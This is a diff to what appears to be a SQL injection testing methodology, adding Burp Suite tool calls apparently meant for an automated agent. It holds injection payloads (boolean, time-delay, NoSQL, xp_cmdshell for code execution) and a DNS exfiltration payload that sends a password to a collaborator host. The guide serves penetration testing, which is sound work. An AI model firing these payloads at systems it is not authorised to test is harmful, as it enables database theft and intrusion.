@@ -227,6 +227,8 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
 
 1. **Enumerate all input vectors** — Use Burp Suite passive scan during normal app usage. Capture every parameter: GET, POST, JSON body, HTTP headers (User-Agent, Referer, X-Forwarded-For), cookies, path segments.
 
+   **Burp wiring:** Call `burp_set_proxy_intercept_state(True)` to capture live traffic, then `burp_get_proxy_http_history()` to review all captured parameters. Filter by params likely to hit a database backend (`id`, `search`, `sort`, `filter`, `q`, `category`).
+
 2. **Identify the tech stack** — Check response headers, error messages, job postings, Wappalyzer, BuiltWith. Determines which payloads to prioritize (MySQL vs PostgreSQL vs MongoDB).
 
 3. **Baseline the response** — Note normal response length, status code, and response time for a clean request. This is your diff baseline.
@@ -235,6 +237,8 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
    - Database error messages (immediate confirmation)
    - Response length change
    - HTTP 500 errors
+
+   **Burp wiring:** Fire each probe via `burp_send_http1_request(content, targetHostname, targetPort, usesHttps)` and inspect the response body in the return value. Save confirmed error-based SQLi with `burp_create_repeater_tab(content, targetHostname, targetPort, usesHttps, tabName="sqli-error-based")`.
 
 5. **Test boolean-based blind** — Send true/false conditions and compare responses:
    - `param=1 AND 1=1` vs `param=1 AND 1=2`
@@ -245,6 +249,8 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
    - PostgreSQL: `param=1; SELECT pg_sleep(5)--`
    - MSSQL: `param=1; WAITFOR DELAY '0:0:5'--`
    - Measure response time delta > 5 seconds = confirmed
+
+   **Burp wiring:** Send each time-delay payload via `burp_send_http1_request()` and compare the response timing in the output. For blind SQLi where even timing is unreliable, use `burp_generate_collaborator_payload()` → inject a DNS-exfil payload (e.g., `SELECT LOAD_FILE(CONCAT('\\\\\\\\',(SELECT password),'.collab.oastify.com\\\\a'))`) → poll `burp_get_collaborator_interactions(payloadId)` for DNS callbacks containing exfiltrated data.
 
 7. **For NoSQL (MongoDB)** — Test object injection via JSON body and PHP-style array params:
    - Replace string value with `{"$gt": ""}` in JSON
@@ -259,6 +265,8 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
    - Stacked queries for RCE (MSSQL `xp_cmdshell`)
 
 10. **Document the full chain** — Capture Burp repeater request/response, automated scanner output, and proof of data extraction (non-sensitive fields only for report).
+
+   **Burp wiring:** Save the full exploit chain with `burp_create_repeater_tab(content, targetHostname, targetPort, usesHttps, tabName="sqli-<type>")` — include the initial probe, the confirmed injection, and any data-extraction queries as separate Repeater tabs.
 
 ---
 
